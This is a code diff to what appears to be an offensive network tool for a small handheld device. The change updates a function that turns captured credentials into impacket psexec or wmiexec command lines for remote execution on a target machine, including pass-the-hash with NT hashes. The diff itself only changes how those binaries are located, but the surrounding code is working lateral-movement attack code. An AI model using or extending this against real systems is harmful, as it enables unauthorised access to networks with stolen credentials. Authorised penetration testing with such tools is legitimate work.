@@ -22,6 +22,7 @@ Controls:
   KEY3     : Exit
 """
 
+import shutil
 import os
 import sys
 import time
@@ -209,16 +210,17 @@ def _build_exec_cmd(cred, target_ip):
     domain = cred.get("domain", "WORKGROUP")
     nt_hash = cred.get("hash", "")
 
-    # Try impacket psexec first
-    if os.path.exists("/usr/local/bin/psexec.py") or os.path.exists("/usr/bin/psexec.py"):
-        psexec = "psexec.py"
+    # Try impacket psexec first. Debian ships it as 'impacket-psexec', upstream
+    # as 'psexec.py'; accept either.
+    psexec = shutil.which("psexec.py") or shutil.which("impacket-psexec")
+    if psexec:
         if nt_hash:
             return [psexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
         return [psexec, f"{domain}/{user}:{password}@{target_ip}"]
 
-    # Fallback: impacket wmiexec
-    if os.path.exists("/usr/local/bin/wmiexec.py") or os.path.exists("/usr/bin/wmiexec.py"):
-        wmiexec = "wmiexec.py"
+    # Fallback: impacket wmiexec (impacket-wmiexec / wmiexec.py)
+    wmiexec = shutil.which("wmiexec.py") or shutil.which("impacket-wmiexec")
+    if wmiexec:
         if nt_hash:
             return [wmiexec, f"{domain}/{user}@{target_ip}", "-hashes", f":{nt_hash}"]
         return [wmiexec, f"{domain}/{user}:{password}@{target_ip}"]
